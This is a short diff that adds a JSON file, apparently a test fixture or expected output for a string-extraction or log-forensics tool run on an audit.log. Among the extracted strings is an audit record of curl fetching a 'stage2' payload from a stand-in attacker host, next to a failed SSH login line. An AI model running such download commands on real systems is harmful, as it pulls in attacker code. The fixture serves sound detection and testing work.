@@ -1,0 +1,12 @@
+{
+  "file": "audit.log",
+  "size_bytes": 184,
+  "sha256": "9f7e04437476d11c23f97b5b7f284dd66708e09bcb30c4bcf169ea3b68cc42d4",
+  "ascii_count": 2,
+  "utf16_count": 0,
+  "ascii": [
+    "type=EXECVE msg=audit(1798365606.123:42): argc=2 a0=\"curl\" a1=\"http://evil.example.com/stage2\"",
+    "Dec 27 10:00:07 host sshd[123]: Failed password for invalid user admin from 203.0.113.99"
+  ],
+  "utf16": []
+}
